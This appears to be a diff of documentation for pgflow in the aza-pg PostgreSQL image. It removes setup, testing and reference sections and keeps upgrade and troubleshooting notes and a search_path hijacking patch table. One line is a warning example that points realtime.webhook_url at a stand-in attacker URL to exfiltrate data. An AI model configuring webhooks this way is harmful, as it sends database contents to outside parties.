@@ -42,26 +42,6 @@ docker run -e POSTGRES_PASSWORD=secret ghcr.io/fluxo-kt/aza-pg:19
 
 **Note**: `:19` is a convenience tag pointing to the latest PostgreSQL 19 build. For production, use specific timestamped tags (`19.0-<timestamp>-single-node`) for reproducible builds.
 
-### New Databases
-
-The `realtime.send()` stub is inherited from `template1`:
-
-```sql
--- Create new database with pgflow support
-CREATE DATABASE my_app TEMPLATE template1;
-
--- Install pgflow schema
-\c my_app
-\i /opt/pgflow/schema.sql
-\i /opt/pgflow/security-patches.sql
-```
-
-Test that it works:
-
-```sql
-SELECT obj_description('pgflow'::regnamespace);  -- pgflow <version>
-```
-
 ### Upgrading Existing Databases
 
 pgflow is installed only when a database is created, so a database keeps its pgflow version when you move to a newer image. Upgrade it yourself, after stopping your pgflow workers and before deploying `@pgflow/client` / `@pgflow/dsl` of the new version:
@@ -77,23 +57,6 @@ docker exec <container> pgflow-upgrade my_app     # or only the ones you name
 - pgflow telemetry stays off: the upgrade never schedules upstream's daily usage report. To opt in, run `SELECT pgflow_telemetry.enable();` (and `SELECT pgflow_telemetry.disable();` to stop).
 
 ## Usage
-
-### Quick Start (Default Database)
-
-In the default database (created via `POSTGRES_DB` environment variable), pgflow is immediately available:
-
-```sql
--- Verify pgflow is installed
-SELECT obj_description('pgflow'::regnamespace);  -- pgflow <version>
-
--- List available pgflow tables
-\dt pgflow.*
-
--- Check pgflow schema version
-SELECT * FROM pgflow.flows LIMIT 0;  -- Verifies schema loaded
-```
-
-**Event Broadcasting**: pgflow workflows trigger `realtime.send()` events, broadcasting via pg_notify, pgmq (optional), and webhooks (optional).
 
 ### Using pgflow in New Databases
 
@@ -244,52 +207,6 @@ SET realtime.webhook_url = 'https://attacker.com/steal-data';  -- DON'T DO THIS
 | **AZA-PGFLOW-001** | get_run_with_states()    | search_path hijacking | Added `SET search_path = ''` |
 | **AZA-PGFLOW-002** | start_flow_with_states() | search_path hijacking | Added `SET search_path = ''` |
 
-## Upstream Tracking
-
-These are **local patches** for compatibility and security. They are tracked internally but not official CVE entries.
-
-## Testing
-
-### Verify Installation
-
-```sql
--- Check realtime.send() exists
-SELECT proname, pronargs
-FROM pg_proc p
-JOIN pg_namespace n ON p.pronamespace = n.oid
-WHERE n.nspname = 'realtime' AND proname = 'send';
-
--- Check pgflow schema
-SELECT COUNT(*) FROM pgflow.flows;
-
--- Installed pgflow version
-SELECT obj_description('pgflow'::regnamespace);  -- pgflow <version>
-```
-
-### Test Event Broadcasting
-
-```sql
--- Start a LISTEN session
-LISTEN pgflow_events;
-
--- Trigger a test event
-SELECT realtime.send(
-  '{"test": "value"}'::jsonb,
-  'test:event',
-  'test_topic',
-  false
-);
-
--- You should receive a notification:
--- Asynchronous notification "pgflow_events" with payload "{...}" received
-```
-
-### Automated Tests
-
-```bash
-bun scripts/test-all.ts scripts/test/test-pgflow.ts   # pgflow in the built image (aza-pg:pg19 by default)
-```
-
 ## Troubleshooting
 
 ### Issue: pgflow schema fails to load
@@ -317,20 +234,6 @@ docker exec <container-name> bash /docker-entrypoint-initdb.d/04a-pgflow-realtim
 
 Note: the script installs into template1 and `POSTGRES_DB`, and needs superuser privileges.
 
-### Issue: Permission denied on realtime.send()
-
-**Symptoms**:
-
-```text
-ERROR:  permission denied for function send
-```
-
-**Solution**: Grant EXECUTE permission to your application role:
-
-```sql
-GRANT EXECUTE ON FUNCTION realtime.send(jsonb, text, text, boolean) TO my_app_role;
-```
-
 ### Issue: Webhook not firing
 
 **Checklist**:
@@ -349,22 +252,3 @@ The pgflow version an image ships is listed in `CHANGELOG.md` per release and in
 - **pg_notify**: immediate, not persisted; listeners must be connected. Real-time UI updates.
 - **pgmq**: durable, table-backed queue. Reliable event processing.
 - **pg_net webhooks**: asynchronous HTTP POST after commit, no retry on failure. External system integration.
-
-## References
-
-- [pgflow Documentation](https://github.com/pgflow-dev/pgflow)
-- [Supabase Realtime](https://supabase.com/docs/guides/realtime)
-- [PostgreSQL LISTEN/NOTIFY](https://www.postgresql.org/docs/current/sql-notify.html)
-- [pgmq Extension](https://github.com/tembo-io/pgmq)
-- [pg_net Extension](https://github.com/supabase/pg_net)
-
-## Contributing
-
-Found a bug or have a suggestion? Please file an issue at: [aza-pg/issues](https://github.com/fluxo-kt/aza-pg/issues)
-
-When reporting pgflow issues, include:
-
-- aza-pg image version
-- pgflow version (`SELECT obj_description('pgflow'::regnamespace);`)
-- Error message and stack trace
-- Steps to reproduce
